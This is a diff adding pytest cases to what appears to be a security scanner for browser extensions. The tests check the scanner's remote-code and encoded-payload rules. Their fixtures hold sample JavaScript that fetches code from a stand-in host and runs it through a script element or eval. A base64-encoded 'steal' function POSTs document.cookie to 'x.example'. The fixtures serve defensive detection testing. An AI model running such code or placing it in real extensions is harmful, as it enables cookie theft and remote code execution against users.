@@ -67,6 +67,29 @@ def test_eval_blocked_by_mv3_csp_in_background(analyze):
     assert f.severity == Severity.INFO and "blocks" in f.description
 
 
+def test_downloaded_code_in_a_script_element_is_blocked_in_extension_pages(analyze):
+    code = "fetch('https://cfg.example/x').then(r => r.text()).then(t => { const s = document.createElement('script'); s.text = t; document.head.appendChild(s); });"
+    report = analyze({
+        "manifest.json": {**MV3, "name": "x", "action": {"default_popup": "popup.html"},
+                          "content_scripts": [{"matches": ["<all_urls>"], "js": ["cs.js"]}]},
+        "popup.html": "<script src='popup.js'></script>",
+        "popup.js": code,
+        "cs.js": code,
+    })  # fmt: skip
+    by_file = {f.evidence[-1].file: f for f in report.findings if f.rule_id == "REMOTE_CODE_EXECUTION"}
+    assert by_file["popup.js"].severity == Severity.INFO and "blocks" in by_file["popup.js"].description
+    assert by_file["cs.js"].severity == Severity.CRITICAL  # injected into the web page: runs under the page's policy
+
+
+def test_sandboxed_pages_may_run_downloaded_code(analyze):
+    report = analyze({
+        "manifest.json": {**MV3, "name": "x", "sandbox": {"pages": ["sb.html"]}},
+        "sb.html": "<script src='sb.js'></script>",
+        "sb.js": "fetch('https://cfg.example/x').then(r => r.text()).then(t => eval(t));",
+    })  # fmt: skip
+    assert finding(report, "REMOTE_CODE_EXECUTION").severity == Severity.CRITICAL
+
+
 def test_remote_code_in_mv2_with_unsafe_eval(analyze):
     report = analyze({
         "manifest.json": {"manifest_version": 2, "version": "2.0", "name": "x",
@@ -114,6 +137,21 @@ def test_obfuscated_and_encoded_payload(analyze):
     assert finding(report, "OBFUSCATED_CODE").severity == Severity.HIGH
     assert "ENCODED_CODE_PAYLOAD" in rule_ids(report)
     assert report.coverage.obfuscated_files == ["cs.js"]
+
+
+def test_base64_json_data_is_not_a_code_payload(analyze):
+    import base64
+    import json
+
+    data = base64.b64encode(json.dumps({"activeKeys": ["chrome_sync", "return_url"] * 8}).encode()).decode()
+    code = base64.b64encode(b"function steal(){ fetch('https://x.example', {method:'POST', body: document.cookie}); return 1; }"
+                            b" var a = window.location.href; const b = chrome.runtime.id;").decode()
+    report = analyze({
+        "manifest.json": {**MV3, "name": "x", "background": {"service_worker": "bg.js"}},
+        "bg.js": f"const settings = '{data}';\nconst payload = '{code}';",
+    })  # fmt: skip
+    f = finding(report, "ENCODED_CODE_PAYLOAD")
+    assert "1 base64 block(s)" in f.description and "steal" in f.description
 
 
 def test_minified_library_is_not_obfuscation(analyze):
